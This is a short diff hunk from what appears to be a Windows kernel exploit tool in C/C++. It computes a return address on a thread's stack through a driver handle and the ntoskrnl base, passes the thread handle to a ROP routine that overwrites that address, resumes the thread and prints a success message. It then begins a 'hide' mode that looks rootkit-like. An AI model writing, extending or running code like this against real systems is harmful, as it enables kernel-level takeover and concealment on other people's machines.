@@ -53,8 +53,9 @@ int main(int argc, char** argv) {
         UINT64 targetret = targetretaddress(driver, stackbase, ntobase);
         printf("target return address to overwrite: %llx\n", targetret);
 
-        ropreturn(driver, ntobase, targetret);
+        ropreturn(driver, ntobase, targetret, (UINT64)getthreadHandle);
         ResumeThread(getthreadHandle);
+        printf("thread ended and it worked :) \n");
     }
 
     else if (mode == "hide" && argc == 3) {
